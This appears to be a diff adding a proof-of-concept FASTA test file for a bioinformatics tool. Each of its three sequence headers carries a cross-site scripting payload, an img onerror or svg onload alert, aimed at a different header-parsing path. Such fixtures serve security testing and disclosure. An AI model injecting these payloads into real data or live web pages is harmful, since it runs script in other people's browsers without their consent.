@@ -1,0 +1,8 @@
+>"><img src=x onerror=alert('XSS-A: accession token (simple format)')> PoC_A
+MKVLATGMA
+
+>sp|'"><svg onload=alert('XSS-B: pipe-format parts[1]')>|PoC_B OS=Homo sapiens
+MKVLATGMA
+
+>safeACC "><img src=x onerror=alert('XSS-C: name field (after first space)')> trailing
+MKVLATGMA
